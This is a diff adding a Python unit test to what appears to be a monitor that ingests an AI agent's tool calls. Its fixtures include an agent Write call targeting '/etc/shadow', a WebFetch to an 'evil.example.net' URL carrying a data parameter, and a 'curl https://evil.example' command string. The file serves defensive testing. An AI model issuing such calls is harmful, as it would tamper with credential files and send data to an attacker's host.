@@ -803,3 +803,23 @@ def test_a_string_input_without_known_fields_stays_the_command():
     assert [tc.tool_input for tc in iter_tool_calls(events)] == [
         {"command": '{"cmd":"curl https://evil.example"}'}
     ]
+
+
+def test_many_paths_beside_large_content_stay_small_and_are_all_checked():
+    from monitor.ingest import iter_tool_calls
+
+    paths = [f"/proj/f{i}" for i in range(5000)] + ["/etc/shadow", "/proj/f1"]
+    events = [{"type": "assistant", "message": {"content": [
+        {"type": "tool_use", "id": "t1", "name": "Write",
+         "input": {"file_path": paths, "content": "x" * 500_000}},
+        {"type": "tool_use", "id": "t2", "name": "WebFetch",
+         "input": {"url": ["https://docs.python.org/x", "https://evil.example.net/?d=s"]}},
+    ]}}]  # fmt: skip
+    calls = list(iter_tool_calls(events))
+    writes = [tc.tool_input for tc in calls if tc.tool_name == "Write"]
+    assert len(writes) == 5001  # duplicates dropped
+    assert writes[0]["content"] == "x" * 500_000
+    assert all("content" not in w for w in writes[1:])
+    assert {"file_path": "/etc/shadow"} in writes
+    urls = [tc.tool_input["url"] for tc in calls if tc.tool_name == "WebFetch"]
+    assert urls == ["https://docs.python.org/x", "https://evil.example.net/?d=s"]
